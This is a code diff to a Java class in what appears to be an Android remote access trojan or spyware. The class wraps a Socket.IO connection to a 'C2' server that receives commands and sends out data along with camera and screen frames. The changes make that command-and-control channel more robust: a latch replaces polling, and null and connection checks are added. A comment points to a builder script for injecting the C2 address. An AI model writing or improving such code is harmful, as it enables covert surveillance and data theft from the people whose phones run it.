@@ -4,6 +4,7 @@ import android.util.Log;
 import org.json.JSONArray;
 import org.json.JSONObject;
 import java.net.URI;
+import java.util.concurrent.CountDownLatch;
 import java.util.concurrent.TimeUnit;
 import io.socket.client.IO;
 import io.socket.client.Socket;
@@ -11,7 +12,8 @@ import io.socket.emitter.Emitter;
 
 /**
  * Wraps Socket.IO client.
- * C2_URL: change to your server address before building.
+ * C2_URL: change to your server address before building,
+ * or inject via builder/build.py --c2 flag.
  */
 public class SocketClient {
 
@@ -24,9 +26,11 @@ public class SocketClient {
         void onCommand(String cmd, JSONObject args);
     }
 
-    private Socket socket;
+    private Socket         socket;
     private final CommandCallback callback;
     private final JSONObject      registerPayload;
+    // latch released on disconnect so connect() unblocks cleanly
+    private final CountDownLatch  disconnectLatch = new CountDownLatch(1);
 
     public SocketClient(String url, JSONObject registerPayload, CommandCallback callback) {
         this.registerPayload = registerPayload;
@@ -43,15 +47,20 @@ public class SocketClient {
         }
     }
 
+    /**
+     * Registers event listeners and blocks the calling thread
+     * until the socket disconnects (or is disconnected externally).
+     */
     public void connect() {
+        if (socket == null) return;
+
         socket.on(Socket.EVENT_CONNECT, args -> {
             Log.d(TAG, "Connected to C2");
             socket.emit("register", registerPayload);
         });
 
-        socket.on("registered", args -> {
-            Log.d(TAG, "Registered: " + args[0]);
-        });
+        socket.on("registered", args ->
+            Log.d(TAG, "Registered: " + args[0]));
 
         socket.on("command", args -> {
             try {
@@ -65,22 +74,27 @@ public class SocketClient {
             }
         });
 
-        socket.on(Socket.EVENT_DISCONNECT, args ->
-            Log.d(TAG, "Disconnected from C2"));
+        socket.on(Socket.EVENT_DISCONNECT, args -> {
+            Log.d(TAG, "Disconnected from C2");
+            disconnectLatch.countDown();
+        });
 
         socket.on(Socket.EVENT_CONNECT_ERROR, args ->
             Log.e(TAG, "Connect error"));
 
         socket.connect();
 
-        // block this thread while connected
-        while (socket.connected() || !socket.id().isEmpty()) {
-            try { TimeUnit.SECONDS.sleep(5); } catch (InterruptedException ignored) {}
+        // Block until disconnect event fires (instead of polling)
+        try {
+            disconnectLatch.await();
+        } catch (InterruptedException ignored) {
+            Thread.currentThread().interrupt();
         }
     }
 
     /** Send a typed data payload to C2. */
     public void emitData(String type, Object data) {
+        if (socket == null || !socket.connected()) return;
         try {
             JSONObject payload = new JSONObject();
             payload.put("type", type);
@@ -93,6 +107,7 @@ public class SocketClient {
 
     /** Send a raw camera/screen frame (base64 JPEG). */
     public void emitFrame(String event, String base64Frame) {
+        if (socket == null || !socket.connected()) return;
         try {
             JSONObject payload = new JSONObject();
             payload.put("frame", base64Frame);
@@ -103,7 +118,10 @@ public class SocketClient {
     }
 
     public void disconnect() {
-        if (socket != null) socket.disconnect();
+        if (socket != null) {
+            socket.disconnect();
+            socket.off();
+        }
     }
 
     public boolean isConnected() {
